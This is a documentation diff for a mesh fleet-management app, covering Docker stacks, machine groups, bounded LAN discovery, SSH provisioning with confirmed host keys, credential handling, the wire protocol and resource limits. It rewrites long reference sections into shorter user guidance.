-which then owns it. Compose would turn a stack that already has the name into this
-file, so a name in use, by containers running or not or by a file kept here, is
-refused (`stack_exists`) unless the request says `replace`; one Portainer deployed
-is refused either way (`stack_portainer`). When the stack does not come up, the
-file that was there before is put back, and a first one that created nothing leaves
-no file, so it can simply be tried again.
-
-Stopping, restarting and removing ask first, for a stack and for a container, and
-the question names the machine and the thing: two machines often have a stack of
-the same name.
-
-A container's ports are kept or refused, never dropped (`bad_port`): an entry that
-is not a port, an address that is not one (left out, it would open the port on
-every address), more than `MAX_PORTS`. One container port may be opened in several
-places.
-
-**Run a container** reads its lines strictly, and a line it does not understand
-stops the whole thing. A port is `[address:]host:container[/udp]`; the address is
-an IPv4 one, a bracketed IPv6 one or `localhost`, and it travels as `address`,
-which every version of the engine side reads. Under the field, each port says who
-will be able to reach it. A second line for the same container port is refused
-here, because an older machine keeps one per port and loses the other silently. This window and **Deploy a
-stack** stay open until the machine has answered; a refusal is shown in them with
-what was typed still there. Closed by hand, the work goes on, the end is a toast,
-and what was typed comes back the next time unless it succeeded.
-
-### On the page
-
-One machine at a time, five views: **Stacks** (a card per stack — owner, state,
-what Update will do, the services with their image status, and the switch that
-adds it to the machine's *Update*), **Containers** (all, or only those outside a
-stack; a standalone container has its own Update), **Images**, **Volumes &
-networks**, and **Portainer**. The summary above them says which engine and which
-compose run there, whether a Portainer is found or connected, and how many
-containers are behind after a check. A long act — an update, a check, a pull, a
-deploy — shows on its card with its elapsed time and is asked about every two
-seconds (`op: answer`) until the node replies; an update's result stays on the
-card, with its output.
-
-The machine is an **argument** of every call, taken when the operator acted; what
-the panel shows (`DK.node`) can be another one by the time an answer is in.
-Changing machine drops everything read from the last one and moves `DK.turn`, and
-an answer from an earlier turn is not drawn. What runs and how it ended are kept
-per machine *and* stack, since two machines often have a stack of the same name; a
-result for a machine no longer shown is announced with its name, and every
-confirmation says which machine it is about.
-
-The switch that adds a stack to the machine's *Update* sends the **whole** list each
-time. Two quick ticks are therefore kept in the page (`CHOSEN`) and sent one after
-the other, or the second would undo the first.
-
-What a machine answers is read as what it was supposed to be (`dockerAnswer`): a
-row that is not one is left out, a word of the wrong type is empty. Numbers
-included, everything is escaped where it is drawn.
-
-## Groups: pointing at several machines at once
-
-A group is **this console's own name** for a set of machines. It says nothing to
-any node in it, grants nobody anything, and never leaves this node — which is
-why the whole of it lives in our ledger.
-
-- A node can be in **several** groups.
-- Membership lives in **one** place, the group's own list. "Which groups is this
-  node in?" is derived from it rather than stored a second time and allowed to
-  disagree — and editing from the node's side is the same edit as editing from
-  the group's.
-- A group only ever names nodes this console still manages: a membership
-  pointing at a node whose grant is gone is a row that looks like a machine and
-  is not one, so revoking removes it.
-- Every edit reads its answer, and a refusal stays in the window. A new name is
-  given with `rename` before the members are written with `set`.
-- **Update the group** runs the same act as *Update* on each node in turn, each with
-  its own chosen stacks. A node that never granted `update` is skipped and said
-  so, rather than sent a request that can only come back denied. The answer's
-  `ok` is true only if at least one machine was asked; `why` gives the reason for
-  each one that was not.
-- **Creating is not editing.** `set` with `create` refuses a name already in use
-  instead of replacing its members, and `rename` refuses one too.
-
-## LAN discovery and provisioning
-
-The **Install on a new machine** section. The scan can run **locally** or on any
-managed node holding `scan` — which is what makes deploying onto a remote site's
-LAN possible.
-
-### Phase 1 — discovering
-
-The scan covers **every network the node is attached to**, at the prefix
-actually in use — not an assumed `/24` around an address. Interfaces and their
-masks are enumerated by `src.ip_utils.local_networks()`, which tries several
-sources in order of reliability and falls through until one answers:
-
-1. `/proc/net/route` (Linux) — the **connected** routes (with no gateway) are by
-   definition the attached networks, with their exact mask;
-2. `ioctl SIOCGIFADDR`/`SIOCGIFNETMASK` on each interface from
-   `socket.if_nameindex()`;
-3. the output of `ip -o -4 addr` or `ifconfig -a` (macOS, BSD);
-4. only as a last resort, the old assumed `/24` around each known address —
-   recognisable in that no interface name is attached to it.
-
-A machine we cannot introspect therefore yields **fewer networks**, never an
-exception.
-
-What is set aside, and why:
-
-| Set aside | Reason |
-|---|---|
-| IPv6 | scanning a /64 does not exist |
-| loopback, link-local (`169.254/16`) | these are not LANs to discover |
-| public prefixes | scanning a public prefix you happen to sit in means scanning strangers |
-| `/31`, `/32` | no hosts to discover (point-to-point links) |
-
-**Networks that are too large.** A `/16` is 65,000 connections: neither a LAN
-discovery nor something you start by accident. A network beyond
-`MAX_NET_ADDRESSES` (4096) is therefore **narrowed around our own address**
-rather than abandoned, and the narrowing is **displayed** (`narrowed from
-10.0.0.0/16`) so the operator can deliberately widen it by typing the prefix
-they want into the *Subnets* field. When there is nothing to centre the slice on
-(the local address is unknown), the network is skipped openly rather than
-scanned in an arbitrary corner.
-
-The scan itself: bounded TCP, the SSH banner read without sending anything.
-Bounds: `MAX_HOSTS = 1024` in total, `MAX_SUBNETS = 16` networks,
-`MAX_CONCURRENCY = 128`, 1.5 s per host, the banner capped. A `/8` given
-**explicitly** is still refused.
-
-### Targeting one precise machine
-
-The *Targets* field accepts four forms, so that "scan my LAN" and "look at
-exactly this machine" go through the same place:
-
-| Input | Effect |
-|---|---|
-| *(empty)* | scans every attached network (automatic detection) |
-| `192.168.1.0/24` | scans that subnet |
-| `192.168.1.42` | **one machine only**, default SSH port |
-| `192.168.1.42:2222` | one machine, explicit port |
-| `nas.lan` / `nas.lan:2222` | one machine by name |
-| `[fd00::5]:2222` | one machine over IPv6 |
-
-Names are resolved **up front**, not left to `open_connection`: that would
-resolve on asyncio's default executor, which is joined at shutdown
-(`gotchas.md` §2). The bounded resolver lives in `ip_utils.bounded_getaddrinfo`,
-shared with the STUN client.
-
-Naming a machine is **not** scanning: a precise host typed by hand is allowed
-wherever it is, including outside the private ranges and over IPv6 — it is a
-connection to a machine the operator pointed at. A public **prefix**, on the
-other hand, stays refused whoever typed it: scanning a public range means
-scanning strangers.
-
-What is not understood (a port out of bounds, a name that does not resolve, a
-refused prefix) comes back **named** in `rejected`, shown below the results and
-logged: a typo reads as a typo, never as "nothing found".
-
-Left empty, automatic detection applies. The networks actually scanned (with
-their interface, and where applicable the `narrowed` note) are shown above the
-results and repeated in the log — "nothing found" is never ambiguous about
-*where* we looked.
-
-For each host found, `ssh-keyscan` fetches the **public host keys** and their
-SHA-256 fingerprints, shown in the list. That pass is **concurrent and under a
-global deadline** (`KEYSCAN_TIMEOUT`): doing it host by host with only a
-per-host timeout left a busy LAN scan motionless for several minutes after the
-sweep finished — seen from a remote node, that reads as "the scan did nothing".
-Hosts not reached keep an empty key list, which the interface already shows as
-"no host key".
-
-### Install options, chosen where the machine is chosen
-
-A machine installed from this page is a machine nobody is going to log into
-afterwards to change its mind, so the install's own switches are part of the
-deploy form rather than something to fix later over SSH:
-
-| Option | What it is |
-|---|---|
-| **docker** | that machine's account joins the `docker` group — ticked by default, as `sudo ./install.sh` grants it on a machine that has docker, and the description says what it is: root on that machine. Unticked, the installer is told `--no-docker` and remembers it across upgrades; left out of the request entirely, `install.sh` decides |
-| **updates** | the one-fixed-command sudo grant (`--no-allow-update` turns it off) |
-| **fleet app** | so the new node can be managed, and can deploy further |
-| install dir / state dir / service name | where it lands, when the defaults are wrong |
-
-Every one of them is a switch `install.sh` already has. Nothing here is a second
-installer — the phase-two script assembles arguments and calls the delivered
-tree's `install.sh`, exactly as before.
-
-And every one of them ends on a command line on a **third** machine, so none of
-it is a string that travelled: a path is checked against a charset and a bound,
-a switch is a boolean, and the node flags come from a list written in the source
-(`fleet_provision.NODE_FLAGS`). What does not validate is dropped, never escaped
-— there is no escaping here to get wrong. It is cleaned on the operator's node
-when the request is built, and cleaned again on the node that will run the SSH.
-
-### Phase 2 — choosing and deploying
-
-The user ticks the machines, gives an SSH user, and **a password, a key, or
-both** (both are tried). Local private keys are detected in `~/.ssh` —
-**metadata only** (path, encrypted or not, the `.pub` comment); key material
-never enters the app's state, it is `ssh -i` that reads the file at connection
-time.
-
-**The machine is recognised before the password leaves.** The search brings back
-each host's keys with their fingerprints. Unless the console marks a key as
-`known`, the page shows the fingerprints and asks, once per machine and key while
-it is open. The keys agreed to are sent as `known_hosts` and are the only ones the
-installation accepts. A machine that showed no key is refused, and nothing is
-sent.
-
-#### Giving a key to a containerised node
-
-A container has no `~/.ssh`: detection finds nothing. Two routes, your choice,
-described in [`docker/docker-compose.yml`](../../docker/docker-compose.yml):
-
-1. **Mount your keys read-only** (`- ${HOME}/.ssh:/root/.ssh:ro`, or a single
-   key). Read-only on purpose: the node only reads a key.
-2. **Import a key from the console** — *Fleet → Install on a new machine → "Load a
-   key…"*. The block is visible **without scanning first**, since giving your
-   key comes before looking for machines.
-
-An imported key is put in the app's **encrypted drawer** (AES-256-GCM under a
-key derived from the node's identity — the same trust boundary as the identity
-file), one drawer entry per key so the state blob stays small. What the
-interface reads (`/api/fleet/keys`) **never** contains the material: an
-identifier, a name, "encrypted or not", the origin.
-
-`ssh -i` wants a path, so an imported key does have to touch a filesystem at
-some point. The window is **one command**: a 0700 temporary directory, a 0600
-file, deleted on the way out (`MaterialisedKey`, the same shape as
-`KnownHosts`). That is this feature's accepted trade-off, and it is bounded.
-
-When provisioning runs on a **remote** node, an imported key has no path over
-there: its **material** travels, in the same end-to-end encrypted payload as the
-password, to a node already enrolled with `provision`, and is wiped there at the
-end of the run. A key from disk travels instead as its mere path.
-
-The Docker image ships `openssh-client`: without it the `provision` capability
-declares itself unavailable, which is correct but useless for an image whose
-whole role that is.
-
-#### Elevation: stated, never guessed
-
-The interface asks explicitly for:
-
-- the login user, and **a password, a key, or both**;
-- a checkbox **"this user can `sudo`"**;
-- if it is unticked, **an account that can** and its password;
-- **where NMesh goes**: *system* (`/opt/nmesh`, a dedicated service account —
-  recommended) or *user* (the login account's home, no root);
-- **the capabilities the new machines grant you** — `full` by default, and
-  `full` too when a request carries no list at all. An **empty** list or an
-  unknown name is refused, here and again on the machine doing the SSH — with
-  the default being everything, reading either as "no choice" would hand over
-  the whole machine. Whoever deploys a machine already has
-  root on it through SSH, and nobody will sit in front of it to grant anything
-  later, so a narrower grant is a door its owner can only reopen by installing
-  again. Untick it and tick less to deploy a machine you will not run yourself.
-
-Nothing is probed: testing whether an account can `sudo` leaves `sudo` failures
-in the target's authentication log, and a machine that logs them is right to do
-so. A *system* install with no way to reach root is refused **before** a session
-is opened, not after the operator has typed everything.
-
-A *user* install runs the node under the login account: everything that account
-starts can then read its identity key. That is the trade-off to take when root
-is not available, and the interface says so.
-
-#### Two SSH sessions, for a precise reason
-
-1. **Delivery** — a **self-extracting bootstrap** (`/bin/sh`, pure POSIX) is
-   pushed on the standard input of `sh -s`. It asks for no privilege, so it
-   cannot want a terminal. It verifies the payload's **SHA-256** **before
-   writing a single file**, unpacks into a staging directory with an
-   **unpredictable name** under the login account's home (so a hostile local
-   user cannot pre-create it), and writes the **pre-authorisation** there in
-   0600.
-2. **Installation** — a second session **with a remote terminal** (`ssh -tt`).
-   That is what lets `sudo` and `su` ask for their password *there*, on a
-   terminal, and the local pty answer it — the same mechanism that answers
-   OpenSSH. In other words: **the elevation secret never enters a script**,
-   exactly like the SSH password. That is the entire reason for the split. What
-   runs there is a file the first session delivered (`deploy.sh`, in the staging
-   directory): `ssh` joins its arguments and gives them to the far shell, so a
-   script passed on the command line is taken apart by it.
-
-**One elevation for the whole install.** The script runs itself again, once, as
-root, and that run writes the pre-authorisation and calls `install.sh`. `su` asks
-for its password every time it is called, and it is typed once. How root is
-reached:
-
-| Login account | What runs | Password asked |
-|---|---|---|
-| already root | the install, directly | none |
-| can `sudo` | `sudo` (`sudo -n` when it asks nothing) | the login account's |
-| cannot, and another account is named | `su` to it; if that account is not root, `sudo` from there (`sudo -S`, since Linux's `su -c` leaves no controlling terminal) | that account's, once for each |
-
-The script writes `::elevate::ask` just before a program that asks, and the run
-as root starts by writing `::elevate::done`. The administrator's password is
-typed **only between the two**: whatever looks like a prompt outside them is
-output, and typing there would put the password in the log, or in some other
-program. In a *user* install, `install.sh` may call `sudo` itself for the
-system's packages; that one prompt, `[sudo] password for`, is answered once.
-
-**A refused password ends the run at once**, with its reason. It used to wait at
-the second prompt until the 30 minutes were over.
-
-That second phase then **calls `./install.sh`** from the delivered tree, and
-installs nothing itself. Dependencies, the dedicated service account, file
-modes, the startup service, the liboqs cache, the configuration file: all of it
-comes from `install.sh`. **A second, weaker installer is exactly how a remote
-deployment ends up less solid than a local one** — that was the case, and it no
-longer is.
-
-The consequence: `install.sh` travels in the payload, and a tree without it is
-refused when the payload is built.
-
-Every step emits a `::step::` marker that the console turns into progress in the
-**Activity** section. On failure, the **last lines the machine actually wrote**
-(bounded) also go into the log: "dependency setup failed" with nothing behind it
-leads nowhere for whoever has to fix it. A machine that refuses to be
-provisioned is a **result**, not an exception: the batch carries on.
-
-A machine's result is `{host, ok, steps, status, error, code, keys, pinned,
-output, joins, join_error, why}`. The last is why no invitation could be made, when the
-machine was left untouched for it. `error` is a sentence, `code` the same reason for a page to act on:
-
-| `code` | What happened |
-|---|---|
-| `""` | installed |
-| `host_key_unconfirmed` | no confirmed host key came with the request; **nothing was sent**. `keys` lists what the machine presents (`{type, line, fingerprint}`): show the fingerprints, and ask again with the confirmed `line`s as `known_hosts` |
-| `host_key_changed` | the machine did not present a confirmed key; nothing was sent. `keys` lists what it presents now (empty from an older node: scan again) |
-| `auth_failed` | the SSH login was refused |
-| `passphrase_refused`, `key_unusable` | the private key could not be opened; no connection was made |
-| `elevation_refused` | the administrator password is wrong, or that account may not become root |
-| `elevation_password_missing` | that account asks for a password and none was given |
-| `install_failed` | `install.sh`, or a step before it, failed: see `output` |
-| `timed_out`, `ssh_failed`, `ssh_client_missing` | too long; the connection failed; no `ssh` on the installing node |
-
-### Phase 3 — taking over trust
-
-The goal is for the new machine to end up trusting the operator — with no human
-to click "accept" on a box with no screen.
-
-Two distinct things happen here, and it is worth not confusing them:
-
-- **membership of the network** — a signed document, a place in the mesh;
-- **the management relationship** — who this machine will *obey*.
-
-**The invitation comes from the node that ran the scan.** It makes a **fresh long
-invitation for each machine** (never shared: one failing must not burn another's) and
-writes it into the pre-authorisation. That node must be one that may invite. For a
-machine at a private address the invitation names that node's own local addresses,
-otherwise the public addresses the network answers at; when the one cannot be made the
-other is tried. On first start the new machine joins with it, as a person would.
-
-It is also the right node topologically: it is on the **same LAN** as the
-machine being installed, and therefore reachable, where the operator may be
-behind a NAT on the other side of the world.
-
-> **The invitation's window.** It is used only **after** the dependencies are
-> installed, which can take tens of minutes on a small machine: it is good for three
-> hours (`fleet_provision.INVITE_SECONDS`), for one machine, and travels over an
-> authenticated SSH channel.
->
-> **Versions must match.** A pre-authorisation written by a node of version 1 carries an
-> invitation that no longer works: the new machine says so in an alert instead of
-> trying. Update the node that deploys first.
-
-The pre-authorisation carries the **operator's node id and public key**
-(delivered over the authenticated SSH channel, which is that side's root of
-trust) and a **single-use token**. Whose releases the machine takes comes with the program
-it is given ([`../Updates/guide`](../Updates/guide#pinning-a-signing-key)). On first start, the node:
-
-1. joins the network with the invitation (`join_and_wait`), and goes on only once a
-   host has let it in;
-2. enrols the operator with the intended capabilities;
-3. proves possession of the token, which lets the operator **bind this brand-new
-   mesh identity to the provisioning run** they just did — and, in the same
-   signed, end-to-end encrypted claim, hands them the **console password** it
-   generated on this start;
-4. **deletes the file** — once that is done, or once the invitation has run out.
-   Until then it tries again, after 15 s and then less and less often, up to
-   every 15 minutes, across restarts too: this is the only invitation the machine
-   will be given, and a first attempt fails for reasons as small as a cable.
+| *(empty)* | every private IPv4 network that machine is attached to |
+| `192.168.1.0/24` | that network |
+| `192.168.1.42`, `nas.lan:2222`, `[fd00::5]:2222` | that one machine |
+
+A public range is always refused: it would be scanning strangers. A network over
+4096 addresses is cut to the part around the searching machine, and says so. An
+entry that is not understood is named under the results.
+
+### 2. Install
+
+Tick the machines, then fill in:
+
+- **SSH user**, with a **password**, an **SSH key**, or both. Keys in `~/.ssh` are
+  listed; **Load a key…** imports one, kept encrypted here. In a container there
+  is no `~/.ssh`: import a key, or mount yours read-only
+  ([`docker/docker-compose.yml`](../../docker/docker-compose.yml)).
+- **What you will be able to do on the new machines** — **full control unless you
+  untick it**. Nobody will be in front of that machine to grant more later, but a
+  machine you are installing for somebody else should get less.
+- **Install options**: whole system (its own service account, needs root) or the
+  SSH user only (**everything that account runs can then read the node's
+  identity key**); how to become root — the SSH user is an administrator, or
+  another account and its password; Fleet, system updates and **Docker there,
+  which is root on that machine**; folders and service name.
+
+**Compare the fingerprints before you accept them.** The page shows the key each
+machine presents, and nothing is sent until you say *They match, install*: a
+password sent to the wrong machine is a password given away. From then on that
+key and no other is accepted. If the machine presents another one, the
+installation stops before the password is sent, and shows it to you.
+
+The installation runs the same `install.sh` as by hand, joins the new machine to
+your network with an invitation good for it alone, and makes you its operator.
+Progress is in **Activity**; a failure shows the last lines the machine wrote.
+One machine failing does not stop the others.
+
+If no invitation can be made, nothing is installed and the page says why.
+*Install all the same* leaves a machine that is in no network until somebody
+invites it. A machine that could not join at first keeps trying until its
+invitation runs out.
 
 ### The new machine's console password
 
-The operator is the one person who has to be able to open that console, and
-the claim already makes them its operator with `full` — more than the password
-opens — so the claim carries it (`console_password`). On the operator's side it
-is accepted only from a claim whose token matched a run this node started, and
-only if it is a password the console itself would accept (printable, 12 to 256
-characters, no surrounding space); anything else is dropped and the machine is
-adopted without it.
+It generates one at its first start and sends it to you, encrypted, with its
+claim. The machine's card offers **Show it**. It can be read again for ten
+minutes after the first time, then it is erased; unread, it is kept 30 days.
+Change it after the first sign-in: **Settings → Console password**, on that
+machine.
 
-It is then held in the app's **encrypted drawer** (`fleet-passwords`), one per
-machine (`MAX_PASSWORDS`, 32), and never written to the activity log, the
-snapshot or the copy older versions read: the *Nodes* page shows "Console password
-waiting" with no secret in it, and **Show it** fetches it from
-`POST /api/fleet/password`. It used to live in memory and be forgotten as it was
-read: a restart, or an answer lost on its way to the page, lost it for good. It now
-survives both — it can be read again for `PASSWORD_GRACE` (10 minutes) after the
-first time, then it is erased, and one never read is erased after 30 days. On the machine itself the password also waits in
-`console.first-password` (`0600`) until the first login there
-([`../Setup/guide`](../Setup/guide)).
+### What happens to your SSH credentials
 
-### When it cannot join
+- Passwords and passphrases live **in memory, for the length of the run**. They
+  are never on disk, on a command line, in the environment or in a log.
+- A key's passphrase is typed only to a local `ssh-add`, never to the far machine.
+- An imported key touches the disk for one command, in a private folder deleted
+  right after.
+- When another machine does the SSH, the credentials go to it end-to-end
+  encrypted and are dropped at the end of the run. **That machine sees them**:
+  Install on others is a right to give only to a machine you trust that much.
 
-If joining fails, the machine claims nothing and says so: claiming would go
-nowhere with no route to anyone, and a "provisioned" machine that is on no
-network must see itself as such.
+## What it can never do
 
-**When no invitation can be made**, the machine is left untouched and its result says
-why (`joins: false`, `join_error`). The form can ask to *install all the same*
-(`alone`): the machine then runs in no network until somebody invites it.
+- Act on a machine that did not agree, or go past the rights it gave.
+- Gain a right without a person on the machine that gives it.
+- Install through a machine whose SSH key nobody confirmed.
+- Choose what the system update runs.
+- Let a machine you manage act on yours: that takes a grant of its own, in the
+  other direction.
+- Show another operator the machines you manage — except one to whom you gave
+  full control here.
+- Turn no answer into a success.
 
-The token is not a long-term secret: it answers once to "is the node that just
-appeared really the one I installed?". The operator keeps only
-`sha256(token)`, and a token claimed twice finds nothing any more.
+## When it does not work
 
-The operator's `node id` must derive from the key delivered with it, or the file
-is rejected — the same invariant as everywhere else.
-
-## SSH credential security
-
-This is the only place in NMesh that holds a **foreign** credential. One rule:
-
-> A credential lives **in memory**, for the length of a run, and **nowhere
-> else**.
-
-- Not on disk, not in `argv` (which `ps` shows to every local user), not in the
-  environment (`/proc/<pid>/environ`), not in a log line, not in the app's
-  drawer, not in a mesh packet in the clear.
-- The mechanism: a **pseudo-terminal**. OpenSSH reads a password only from its
-  controlling terminal; we give it one, write the secret into it at the prompt,
-  and close it again.
-- Each prompt is answered **once only**: a re-prompt means the secret was wrong,
-  and replaying it would only burn attempts against a lockout. The run stops there.
-- **A key's passphrase is typed on this machine only, before any connection.** An
-  agent of the run's own is started, `ssh-add` opens the key into it, and `ssh` is
-  given the agent and the *public* half. The terminal `ssh` runs on shows what the
-  far machine writes, and any machine can write "Enter passphrase for key"; there,
-  it is never typed. The agent is killed and its directory removed when the run ends.
-- `SshCredentials` has no `__dict__` (`__slots__`) and its `repr` is redacted: an
-  accidental `print` or a traceback rendering its locals leaks nothing. `wipe()`
-  drops the references as soon as the run ends (CPython `str` being immutable,
-  the honest bound is "not kept", not "erased from RAM").
-- **With no confirmed host key, there is no run**: the password would go to
-  whichever machine answered. It is refused before `ssh` is started
-  (`host_key_unconfirmed`), with the keys the machine presents for a person to
-  compare. `ssh` itself is always told `StrictHostKeyChecking=yes`, with an empty
-  list when there is none.
-- Host keys are **not** accepted blindly: the scan shows the fingerprints, the
-  operator confirms, and the run pins exactly those in a throwaway `known_hosts`
-  (0600, deleted afterwards) with `StrictHostKeyChecking=yes`. That is TOFU with
-  a human in the loop, not an `accept-new` that signs for any interceptor.
-- `IdentitiesOnly=yes`, and no agent but the run's own: what authenticates is what the
-  operator chose, not what the agent happens to contain.
-
-**When provisioning runs on a remote node**, the credential crosses the mesh
-inside the **end-to-end encrypted** DATA payload, to a node the operator
-explicitly enrolled with `provision`, and is wiped there as soon as the run
-ends. That trust is already total — `provision` means the remote node runs code
-we send it — so it adds no exposure the enrolment did not already grant. It is
-an explicit choice, not an oversight.
-
-### Why OpenSSH rather than an SSH stack in Python
-
-Rewriting SSH means rewriting protocol cryptography (key exchange, host-key
-verification, channel multiplexing) on the path that provisions new machines.
-The charter puts security first and prefers not to invent crypto: the system's
-`ssh` binary is audited, ubiquitous, and adds **no** Python dependency. The cost
-is a runtime requirement (an `ssh` client on the provisioning machine), which we
-**detect and report** instead of turning it into a silent weakness.
-
-## Installing / enabling a built-in app
-
-The registry: [`src/app_registry.py`](../../src/app_registry.py). Two distinct
-states, because they do not mean the same thing:
-
-- **installed** — this node keeps the app's state. **Uninstalling purges its
-  encrypted drawer** (ledger, history). That is real and irreversible, not a
-  flag.
-- **enabled** — the app is plugged into the mesh right now. Disabling stops it
-  and closes its section; its state survives, so re-enabling picks up where you
-  were.
-
-From the console: the **Apps** section, the Install / Enable / Disable /
-Uninstall buttons. On the command line: `--fleet`, `--no-chat`. The choice is
-persisted in `<data>/apps.json` (no secrets: names and two booleans; a corrupt
-file gives back the defaults, never an app enabled that the operator did not
-enable).
-
-## Protocol (inside the `fleet` section of the DATA plane)
-
-```
-a signed request : type(1) ‖ alen(2) ‖ assertion ‖ json_body
-a reply          : type(1) ‖ json_body
-the shell stream : type(1) ‖ sid(16) ‖ raw bytes
-```
-
-| Type | Val | Direction | Signed |
-|---|---|---|---|
-| `ENROL_REQUEST` | 0x01 | operator → node | signed, `fleet.enrol` |
-| `ENROL_GRANT` / `_DENY` / `_REVOKE` | 0x02–0x04 | ↔ | signed, `fleet.grant` |
-| `PREAUTH_CLAIM` | 0x05 | new node → operator | signed, `fleet.preauth`: `{token, caps, host, console_password?}` |
-| `ENROL_NARROW` | 0x06 | operator → node (handing a right back) | signed, `fleet.narrow`: `{caps, withdraw?}` |
-| `STATUS_REQUEST` / `_REPORT` | 0x10 / 0x11 | → / ← | the request only |
-| `ERROR` | 0x12 | ← | — |
-| `UPDATE_REQUEST` / `_OUTPUT` / `_RESULT` | 0x20–0x22 | → / ← / ← | the request only |
-| `SHELL_OPEN` / `_OPENED` | 0x30 / 0x31 | → / ← | the opening only |
-| `SHELL_INPUT` / `_OUTPUT` / `_RESIZE` / `_CLOSE` | 0x32–0x35 | ↔ | bound to the `sid` |
-| `SCAN_REQUEST` / `_RESULT` | 0x40 / 0x41 | → / ← | the request only |
-| `PROVISION_REQUEST` / `_PROGRESS` / `_RESULT` | 0x42–0x44 | → / ← / ← | the request only |
-| `CONSOLE_REQUEST` / `_REPLY` | 0x50 / 0x51 | → / ← | the request only (`fleet.manage`) |
-| `CONSOLE_SESSION` / `_ISSUED` | 0x52 / 0x53 | → / ← | the request only (`fleet.passwordless`) |
-| `FILE_REQUEST` / `_REPLY` / `_DATA` | 0x70–0x72 | → / ← / ← | the request only (`fleet.shell`) |
-| `DOCKER_REQUEST` / `_REPLY` | 0x80 / 0x81 | → / ← | the request only (`fleet.docker`) |
-| `LOGS_REQUEST` / `_REPLY` | 0x90 / 0x91 | → / ← | the request only (`fleet.logs`) |
-| `LINKS_REQUEST` / `_REPLY` | 0xA0 / 0xA1 | → / ← | the request only (`fleet.links`) |
-
-`DOCKER_REQUEST` carries a **named operation** rather than having a message type
-per container verb: that would be twenty entries in the dispatch table for one
-capability, and the capability is the gate. An operation that is not in the table
-is refused by name.
-
-The operations: `overview`, `containers`, `container`, `logs`, `act`, `images`,
-`stats` (CPU share and memory of up to `MAX_STATS` running containers, sampled
-side by side and shown when they arrive), `volumes`, `networks`, `remove_image`
-(a name that is not an image, or that contains `..` because it becomes part of a
-request path, never reaches the socket), `pull`, `deploy` (one container),
-`stacks`, `stack` (`start`, `stop`, `restart`, `down`, `update`), `stack_file`,
-`check`, `recreate`, `deploy_stack`, `portainer` (connect or forget) and
-`portainer_probe`. What each does is the Docker section above.
-
-`pull`, `deploy`, `deploy_stack`, `check`, `recreate` and `stack` with
-`update` are **slow**: counted against `MAX_DOCKER_SLOW` as well as
-`MAX_DOCKER_CALLS`, so a page can still read a machine whose stacks are being
-updated. One stack is changed by one act at a time (`_stacks_busy`).
-
-**No new mesh packet type**: everything travels in `DATA`, section
-`builtin_id("fleet")`. The node's management plane is untouched.
-
-Replies are not signed: they take the already authenticated E2E channel, and are
-accepted only if they answer a `rid` **we** issued, for that kind of action,
-**from the node** we sent it to. An unsolicited reply is dropped. The same holds
-for an error, for an update's output and for provisioning progress.
-
-### What comes back is typed before it is kept
-
-A managed node is an adversary that happens to hold a grant, and its answers end
-on the page that also holds the button to revoke it. So `fleet_report` brings
-every field a console reads to its declared type on the way in:
-
-- a **status** becomes exactly the shape of `fleet_host.collect_status`, unknown
-  fields dropped, `None` where that machine said nothing usable; the ledger does
-  it again when it **loads**, for what an earlier version saved as sent;
-- a **scan** keeps literal addresses, ports, banners and host keys, nothing else;
-- a **docker** answer has its rows and counters typed for the operation *we*
-  asked, whatever the answer calls itself;
-- `NaN`, `Infinity` and numbers past a float are read as nothing at all
-  (`_load_json`, `fleet_links`): Python writes them back, and no browser parses
-  the document they are in.
-
-Nothing is refused over a bad field, except a status that is not one: that
-request fails, in words. The page escapes and isolates what it draws as well;
-neither side counts on the other.
-
-### What leaves, and what gives way on a slow link
-
-Everything this node answers goes through one queue per peer
-(`fleet_outbox.Outboxes`), drained by one task: frames leave in the order they
-were said, and a slow peer holds up nobody else. Only terminal output has a path
-of its own (`_drain_shell`). Three kinds of frame:
-
-| Kind | What | When there are too many |
-|---|---|---|
-| kept | answers, results, the steps of an update, a shell closing | never dropped |
-| stream | a command's output, a pushed log line, the current links | the **oldest** gives way: an update then says how many pieces were skipped before it says it finished, and the next log push counts the lines in `lost` |
-| refusal | "not authorised", "busy" | the newest is dropped — anybody can cause one |
-
-An answer is never dropped because the bound sits where the work begins.
-`_admit` reads the ledger, then refuses in words — *that node is busy — ask again
-in a moment* — when `MAX_WAITING` answers are already waiting for that peer or
-`MAX_JOBS` pieces of work are running. One operator cannot hold them all: a
-peer has `MAX_PEER_JOBS` (24), and the last `SPARE_JOBS` (16) places go only to a
-peer that has fewer than `FEW_JOBS` (4). Nothing has been counted at that point,
-and what is counted afterwards (console calls, file and docker operations, per
-peer) is given back when the job ends however it ends (`_spawn(…, release)`).
-
-Every reply used to be a task among sixty-four, and the sixty-fifth was thrown
-away in silence: a talkative update on a slow link lost its own result and showed
-"in progress" for ever, and eight file requests dropped that way left "too many
-file operations in flight" until the node restarted.
-
-## Bounds
-
-| Constant | Value |
+| What you see | What to do |
 |---|---|
-| `MAX_BODY` | 56,000 B per JSON frame |
-| `MAX_SHELLS` | 4 shells hosted at once |
-| `SHELL_IDLE_TIMEOUT` | 900 s silent and unattended |
-| `SHELL_UNATTENDED` / `SHELL_YIELD` | 4 h unattended, then ended / 300 s unattended, then gives its place when all are taken |
-| `SHELL_PASTE_MAX` / `SHELL_IN_MAX` | 256 KiB typed in one go / 512 KiB waiting for the program to read |
-| `SHELL_INPUT_MAX` | 8192 B per input frame |
-| `MAX_INFLIGHT` | 64 calls waited on, and 64 machines followed, at once on the operator side |
-| `fleet_requests.MAX_OPEN` | 1024 questions remembered by an operator |
-| `MAX_JOBS` | 64 pieces of work running at once, 24 per peer; past that a request is refused, in words |
-| `MAX_STRANGERS` / `PENDING_HOLD` | 16 strangers' requests per pool / 10 min before one may give way |
-| `MAX_NOTICES` / `NOTICE_TTL` | 256 endings said again / for 30 days |
-| `fleet_outbox.MAX_WAITING` / `MAX_STREAM` / `MAX_REFUSALS` | 64 / 64 / 32 frames waiting per peer: answers (new requests are refused past it), output (the oldest gives way), refusals |
-| `fleet_outbox.MAX_PEERS` | 320 peers a refusal may open a queue for |
-| `MAX_REQUESTS` / `REQUEST_WINDOW` | 64 signed requests per 10 s from a sender this node granted nothing; a breach is reported to the node at weight 2 |
-| `MAX_OPERATOR_REQUESTS` | 1024 per 10 s from a node a human here granted a capability to (`FleetState.is_operator`), reported at weight 1 — see below |
-| `MAX_OPERATORS` / `MAX_MANAGED` | 64 / 4096 |
-| `MAX_PENDING_IN` / `MAX_PENDING` | 32 requests waiting for a human here / 256 of ours waiting for an answer (TTL 7 days) |
-| `UPDATE_TIMEOUT` / `SCAN_TIMEOUT` | 1800 s / 300 s |
-| `MAX_PAYLOAD` | 16 MB pushed at provisioning |
-| `MAX_SSH_KEYS` / `MAX_SSH_KEY_BYTES` | 8 imported keys / 64 KB per key |
